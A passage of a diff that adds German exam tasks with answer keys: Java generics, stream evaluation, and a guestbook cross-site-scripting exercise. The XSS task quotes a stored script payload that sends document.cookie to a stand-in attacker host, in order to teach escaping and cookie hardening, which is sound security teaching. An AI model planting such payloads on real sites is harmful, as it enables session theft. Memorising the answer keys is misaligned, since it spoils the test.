+      "  for (T x : liste) if (x.compareTo(max) > 0) max = x;",
+      "  return max;",
+      "}"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Typsichere Lagerfächer mit Generics umsetzen",
+    "punkte": 22,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, was beim Ausführen des bisherigen Codes ausgegeben wird und was danach passiert."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Zeile 1: SCHRAUBE M6",
+       "Danach bricht das Programm mit einer ClassCastException ab, weil 42 ein Integer ist und nicht in String umgewandelt werden kann."
+      ],
+      "hinweise": [
+       {
+        "text": "Zeile 1: SCHRAUBE M6",
+        "punkte": 1
+       },
+       {
+        "text": "danach ClassCastException, weil 42 ein Integer ist",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, wie Generics diesen Fehler verhindern."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Ohne Typangabe nimmt die Liste beliebige Objekte auf, der Fehler zeigt sich erst zur Laufzeit.",
+       "Mit List<String> lehnt bereits der Compiler fach.add(42) ab und die Typumwandlung entfällt."
+      ],
+      "hinweise": [
+       {
+        "text": "ohne Typangabe beliebige Objekte, Fehler erst zur Laufzeit",
+        "punkte": 1
+       },
+       {
+        "text": "mit List<String> lehnt der Compiler fach.add(42) ab, Typumwandlung entfällt",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie die Klasse Fach<T> mit Konstruktor (Kapazität), lege(T artikel): boolean und nimm(): T."
+      ],
+      "punkte": 7,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 18
+      },
+      "loesung": [
+       "public class Fach<T> {",
+       "  private final Deque<T> inhalt = new ArrayDeque<>();",
+       "  private final int kapazitaet;",
+       "  public Fach(int kapazitaet) {",
+       "    if (kapazitaet < 1) throw new IllegalArgumentException(\"Kapazität mindestens 1\");",
+       "    this.kapazitaet = kapazitaet;",
+       "  }",
+       "  public boolean lege(T artikel) {",
+       "    if (inhalt.size() >= kapazitaet) return false;",
+       "    inhalt.addLast(artikel);",
+       "    return true;",
+       "  }",
+       "  public T nimm() {",
+       "    if (inhalt.isEmpty()) throw new NoSuchElementException(\"Fach leer\");",
+       "    return inhalt.pollFirst();",
+       "  }",
+       "}"
+      ],
+      "hinweise": [
+       {
+        "text": "generischer Typparameter T, Ablage als Warteschlange (FIFO)",
+        "punkte": 2
+       },
+       {
+        "text": "Konstruktor prüft Kapazität",
+        "punkte": 1
+       },
+       {
+        "text": "lege liefert false, wenn voll, sonst hinten anfügen und true",
+        "punkte": 2
+       },
+       {
+        "text": "nimm liefert den ältesten Artikel, leeres Fach meldet Fehler",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "ergaenzen",
+      "text": [
+       "Ein Fach hat die Kapazität 2. Nacheinander werden \"A\", \"B\" und \"C\" gelegt, danach wird einmal genommen. Ergänzen Sie die Rückgaben."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Aufruf",
+        "Rückgabe"
+       ],
+       "zeilen": [
+        [
+         "lege(\"A\")",
+         {
+          "loesung": [
+           "true"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "lege(\"B\")",
+         {
+          "loesung": [
+           "true"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "lege(\"C\")",
+         {
+          "loesung": [
+           "false"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "nimm()",
+         {
+          "loesung": [
+           "A",
+           "\"A\""
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "Rückgaben: lege(\"A\") true, lege(\"B\") true, lege(\"C\") false, weil das Fach voll ist, nimm() liefert \"A\"."
+      ]
+     },
+     {
+      "nr": "ea",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie die Rückgaben von groesstes(List.of(12, 7, 30, 4)) und groesstes(List.of(\"Dübel\", \"Anker\", \"Zwinge\"))."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "luecke",
+       "felder": [
+        {
+         "name": "Zahlenliste",
+         "art": "zahl",
+         "loesung": [
+          "30"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "Textliste",
+         "art": "text",
+         "loesung": [
+          "Zwinge",
+          "\"Zwinge\""
+         ],
+         "punkte": 1
+        }
+       ]
+      },
+      "loesung": [
+       "groesstes(List.of(12, 7, 30, 4)) liefert 30.",
+       "groesstes(List.of(\"Dübel\", \"Anker\", \"Zwinge\")) liefert \"Zwinge\", weil Zeichenketten zeichenweise verglichen werden und Z nach D und A kommt."
+      ],
+      "anlagen": [
+       "2"
+      ]
+     },
+     {
+      "nr": "eb",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie die Schranke T extends Comparable<T>."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Die Schranke erlaubt nur Typen, die sich mit compareTo vergleichen lassen, zum Beispiel Integer und String.",
+       "Ein Aufruf mit einem Typ ohne Comparable wird schon beim Übersetzen abgelehnt."
+      ],
+      "hinweise": [
+       {
+        "text": "nur Typen erlaubt, die sich mit compareTo vergleichen lassen (Integer, String)",
+        "punkte": 2
+       },
+       {
+        "text": "Typ ohne Comparable wird beim Übersetzen abgelehnt",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "2"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u188",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 188,
+   "firma": "Malerbetrieb Haas",
+   "ausgangssituation": [
+    "Der Malerbetrieb Haas wertet seine Aufträge in Java aus. Ein Auftrag ist als record definiert, die Daten und die Auswertung stehen in Anlage 1."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Aufträge und Auswertung (Java)",
+     "zeilen": [
+      "record Auftrag(String kunde, String art, double flaeche, boolean erledigt) {}",
+      "List<Auftrag> auftraege = List.of(",
+      "  new Auftrag(\"Kurz\", \"Innen\", 42.5, true),",
+      "  new Auftrag(\"Lenz\", \"Fassade\", 120.0, false),",
+      "  new Auftrag(\"Moll\", \"Innen\", 18.0, false),",
+      "  new Auftrag(\"Kurz\", \"Fassade\", 64.0, true),",
+      "  new Auftrag(\"Nagel\", \"Innen\", 30.5, false));",
+      "double offenInnen = auftraege.stream()",
+      "  .filter(a -> !a.erledigt())",
+      "  .filter(a -> a.art().equals(\"Innen\"))",
+      "  .mapToDouble(Auftrag::flaeche).sum();",
+      "List<String> grosseKunden = auftraege.stream()",
+      "  .filter(a -> a.flaeche() > 40)",
+      "  .map(Auftrag::kunde).distinct().sorted().toList();",
+      "Map<String, Double> proArt = auftraege.stream()",
+      "  .collect(Collectors.groupingBy(Auftrag::art, Collectors.summingDouble(Auftrag::flaeche)));"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Aufträge mit Lambda-Ausdrücken auswerten",
+    "punkte": 21,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie die Werte von offenInnen, grosseKunden und proArt."
+      ],
+      "punkte": 5,
+      "antwort": {
+       "form": "luecke",
+       "felder": [
+        {
+         "name": "offenInnen",
+         "art": "zahl",
+         "loesung": [
+          "48.5"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "grosseKunden",
+         "art": "text",
+         "loesung": [
+          "[Kurz, Lenz]",
+          "Kurz, Lenz"
+         ],
+         "punkte": 2
+        },
+        {
+         "name": "proArt Innen",
+         "art": "zahl",
+         "loesung": [
+          "91"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "proArt Fassade",
+         "art": "zahl",
+         "loesung": [
+          "184"
+         ],
+         "punkte": 1
+        }
+       ]
+      },
+      "loesung": [
+       "offenInnen: offene Innenaufträge Moll und Nagel, 18,0 + 30,5 = 48,5",
+       "grosseKunden: Flächen über 40 haben Kurz (42,5), Lenz (120,0) und Kurz (64,0), nach distinct und sorted bleibt [Kurz, Lenz]",
+       "proArt: Innen 42,5 + 18,0 + 30,5 = 91,0 und Fassade 120,0 + 64,0 = 184,0",
+       "Die Reihenfolge der Einträge in der Map ist bei groupingBy nicht festgelegt."
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie die Begriffe Lambda-Ausdruck und Methodenreferenz am Code."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Lambda-Ausdruck: eine anonyme Funktion wie a -> !a.erledigt(), links der Parameter, rechts der Ausdruck.",
+       "Methodenreferenz: Kurzform Auftrag::flaeche für a -> a.flaeche(), wenn nur eine vorhandene Methode aufgerufen wird.",
+       "Lambdas implementieren ein funktionales Interface, hier zum Beispiel Predicate<Auftrag> bei filter."
+      ],
+      "hinweise": [
+       {
+        "text": "Lambda: anonyme Funktion wie a -> !a.erledigt(), implementiert ein funktionales Interface (Predicate)",
+        "punkte": 2
+       },
+       {
+        "text": "Methodenreferenz: Auftrag::flaeche als Kurzform für a -> a.flaeche()",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, warum Zwischenoperationen wie filter erst bei einer Endoperation ausgeführt werden."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Streams arbeiten verzögert (lazy): Zwischenoperationen beschreiben nur die Verarbeitung.",
+       "Erst eine Endoperation wie sum, toList oder collect startet den Durchlauf, jedes Element läuft dann einmal durch alle Stufen."
+      ],
+      "hinweise": [
+       {
+        "text": "Streams verzögert (lazy), Zwischenoperationen beschreiben nur die Verarbeitung",
+        "punkte": 2
+       },
+       {
+        "text": "Endoperation (sum, toList, collect) startet den Durchlauf",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie eine Auswertung, die die durchschnittliche Fläche aller offenen Aufträge berechnet."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 6
+      },
+      "loesung": [
+       "OptionalDouble schnitt = auftraege.stream()",
+       "  .filter(a -> !a.erledigt())",
+       "  .mapToDouble(Auftrag::flaeche).average();",
+       "System.out.printf(\"%.2f%n\", schnitt.orElse(0.0));"
+      ],
+      "hinweise": [
+       {
+        "text": "Filter auf offene Aufträge",
+        "punkte": 1
+       },
+       {
+        "text": "mapToDouble und average",
+        "punkte": 2
+       },
+       {
+        "text": "OptionalDouble mit Ersatzwert ausgegeben",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie das Ergebnis Ihrer Auswertung auf zwei Nachkommastellen."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "m²",
+       "ergebnis": 56.17,
+       "toleranz": 0.005,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "Offene Aufträge: Lenz 120,0, Moll 18,0, Nagel 30,5",
+       "Summe 168,5, Anzahl 3, Durchschnitt 168,5 / 3 = 56,1666..., Ausgabe 56,17 (bei deutscher Ländereinstellung mit Komma)"
+      ],
+      "hinweise": [
+       {
+        "text": "offene Aufträge Lenz, Moll, Nagel mit Summe 168,5",
+        "punkte": 1
+       },
+       {
+        "text": "168,5 / 3",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "f",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, was bei einer leeren Liste passiert."
+      ],
+      "punkte": 2,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 3
+      },
+      "loesung": [
+       "Bei einer leeren Liste ist das OptionalDouble leer, orElse liefert dann den Ersatzwert 0,0 statt eines Fehlers."
+      ],
+      "hinweise": [
+       {
+        "text": "OptionalDouble leer, orElse liefert den Ersatzwert 0,0 statt eines Fehlers",
+        "punkte": 2
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u189",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 189,
+   "firma": "Pension Haus Ortlieb",
+   "ausgangssituation": [
+    "Die Pension Haus Ortlieb betreibt auf ihrer Webseite ein Gästebuch. Einträge werden in einer Datenbank gespeichert und für alle Besucher angezeigt. Den Python-Code für die Anzeige und zwei Einträge zeigt Anlage 1.",
+    "Die Anmeldung der Pensionsinhaberin für die Verwaltung läuft über ein Sitzungs-Cookie auf derselben Seite."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Anzeige und zwei Einträge",
+     "zeilen": [
+      "def eintrag_html(name, text):",
+      "  return f\"<div class='eintrag'><b>{name}</b>: {text}</div>\"",
+      "",
+      "Eintrag eines Besuchers:",
+      "<script>fetch('https://boese.example/?c=' + document.cookie)</script>",
+      "",
+      "Eintrag eines anderen Gastes:",
+      "<b>Super</b> & \"toll\""
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Gästebuch gegen Cross-Site-Scripting schützen",
+    "punkte": 21,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, welche Art von Angriff vorliegt und wie er abläuft."
+      ],
+      "punkte": 5,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 6
+      },
+      "loesung": [
+       "Es handelt sich um gespeichertes (persistentes) Cross-Site-Scripting.",
+       "Der Skriptcode wird gespeichert und unverändert in die Seite eingefügt, jeder Browser führt ihn beim Anzeigen aus.",
+       "Das Skript sendet die Cookies des Besuchers an den Server des Angreifers."
+      ],
+      "hinweise": [
+       {
+        "text": "gespeichertes (persistentes) Cross-Site-Scripting",
+        "punkte": 1
+       },
+       {
+        "text": "Skript gespeichert und unverändert eingefügt, jeder Browser führt es aus",
+        "punkte": 2
+       },
+       {
+        "text": "Skript sendet die Cookies an den Server des Angreifers",
+        "punkte": 1
+       },
+       {
+        "text": "Skript läuft im Kontext der Seite, der Browser hält es für vertrauenswürdig",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie den Schaden, den der Angriff hier anrichten kann."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Öffnet die Inhaberin das Gästebuch angemeldet, kann der Angreifer mit ihrem Sitzungs-Cookie die Verwaltung übernehmen (Session Hijacking).",
+       "Auch alle anderen Besucher führen das Skript aus und geben ihre Cookies preis."
+      ],
+      "hinweise": [
+       {
+        "text": "angemeldete Inhaberin öffnet das Gästebuch, Sitzungs-Cookie wird gestohlen",
+        "punkte": 1
+       },
+       {
+        "text": "Angreifer übernimmt die Verwaltung (Session Hijacking)",
+        "punkte": 1
+       },
+       {
+        "text": "auch Daten der übrigen Besucher betroffen",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "korrigieren",
+      "text": [
+       "Korrigieren Sie die Funktion eintrag_html so, dass Eingaben sicher ausgegeben werden."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "import html",
+       "def eintrag_html(name, text):",
+       "  return (\"<div class='eintrag'><b>\" + html.escape(name) + \"</b>: \" + html.escape(text) + \"</div>\")",
+       "html.escape ersetzt die Sonderzeichen <, >, &, \" und ' durch HTML-Entitäten, der Browser zeigt sie als Text an.",
+       "Die Kodierung erfolgt bei der Ausgabe, passend zum Kontext HTML, weil dieselben Daten auch an anderer Stelle verwendet werden."
+      ],
+      "hinweise": [
+       {
+        "text": "html.escape für name und text",
+        "punkte": 2
+       },
+       {
+        "text": "Kodierung bei der Ausgabe, passend zum Kontext HTML",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie die HTML-Ausgabe Ihrer Funktion für den Text des zweiten Gastes (nur den kodierten Text)."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "luecke",
+       "felder": [
+        {
+         "name": "kodierter Text",
+         "art": "text",
+         "loesung": [
+          "&lt;b&gt;Super&lt;/b&gt; &amp; &quot;toll&quot;",
+          "&lt;b&gt;Super&lt;/b&gt; &amp; &#x27;toll&#x27;"
+         ],
+         "punkte": 4
+        }
+       ]
+      },
+      "loesung": [
+       "&lt;b&gt;Super&lt;/b&gt; &amp; &quot;toll&quot;",
+       "Der Gast sieht seinen Text wörtlich, eine Fettschrift wird nicht mehr ausgeführt."
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie drei weitere Schutzmaßnahmen auf Ebene von Cookie, Browser und Eingabe."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "Cookie: Sitzungs-Cookie mit HttpOnly, Secure und SameSite setzen, dann kann JavaScript es nicht lesen.",
+       "Browser: Content-Security-Policy, die nur Skripte der eigenen Domain erlaubt und Inline-Skripte sperrt.",
+       "Eingabe: Länge begrenzen und nur erwartete Zeichen zulassen, zusätzlich eine Template-Engine mit automatischer Kodierung nutzen."
+      ],
+      "hinweise": [
+       {
+        "text": "Cookie: HttpOnly, Secure, SameSite",
+        "punkte": 2
+       },
+       {
+        "text": "Browser: Content-Security-Policy, nur eigene Skripte, keine Inline-Skripte",
+        "punkte": 2
+       },
+       {
+        "text": "Eingabe: Länge begrenzen, erwartete Zeichen, Template-Engine mit automatischer Kodierung",
+        "punkte": 2
+       }
+      ]
+     }
+    ]
+   }
+  }
+ ]
+}
